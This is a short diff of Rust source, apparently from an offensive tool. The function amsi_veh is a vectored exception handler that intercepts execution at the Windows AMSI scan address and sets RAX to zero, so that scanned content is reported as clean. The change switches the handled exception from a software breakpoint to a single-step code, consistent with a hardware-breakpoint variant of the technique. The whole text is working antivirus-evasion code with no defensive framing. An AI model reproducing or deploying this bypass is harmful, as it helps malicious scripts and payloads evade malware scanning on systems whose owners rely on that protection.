@@ -97,7 +97,7 @@ unsafe extern "system" fn amsi_veh(info: *mut c_void) -> i32 {
     let code = *(record as *const u32);
     let rip  = *(ctx.add(OFF_RIP) as *const u64);
 
-    if code == 0x8000_0003 && rip == AMSI_ADDR {
+    if code == 0x8000_0004 && rip == AMSI_ADDR {
         dbg_log(&format!("VEH HIT code={:#x} rip={:#x} amsi={:#x}", code, rip, AMSI_ADDR));
         *(ctx.add(OFF_RAX) as *mut u64) = 0;
 
